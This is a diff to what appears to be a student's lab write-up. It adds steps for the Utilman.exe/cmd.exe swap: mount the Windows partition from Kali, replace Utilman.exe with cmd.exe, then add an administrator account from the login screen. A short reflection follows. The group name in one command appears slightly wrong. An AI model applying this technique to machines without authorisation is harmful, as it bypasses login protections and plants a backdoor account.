@@ -17,3 +17,22 @@ Now, your Windows machine should start up on Kali.
 
 ### Changing Things with Physical Access
 1. List your disks on the Kali machine: `lsblk`
+
+The Windows partition will be the 60 gb one. In my case, it was sda2. Now you need to mount it.
+1. Create a directory to mount the partition on: `mkdir mountpoint`
+2. Mount the partition: `sudo mount /dev/sda2 mountpoint`
+
+Once you've mounted it, you need to get to System32 and change the names of Utilman.exe and cmd.exe.
+1. Go to System32: `cd mountpoint/Windows/System32`
+2. Change Utilman.exe to a different name: `cp Utilman.exe Utilman2.exe`
+3. Change cmd to Utilman: ` cp cmd.exe Utilman.exe`
+
+Now shut down your machine and boot up in the Windows machine. You can open up cmd by hitting ctrl+u. Now add an administrator user.
+1. Create a user: `net user Kali password /add`
+2. Make them an administrator: `net localgroup Administrator Kali /add`
+
+You should also make sure you go back and revert cmd and Utilman to their original state.
+
+# Reflection
+
+Overall this assignment was fairly simple. I originally had issues mounting everything because I mounted the wrong partition and had to revert everything. Past that, it wasn't too difficult aside from struggling with my laptop that has a fried GPU. It was interesting seeing that this is something that can work, as I wasn't aware of this. 
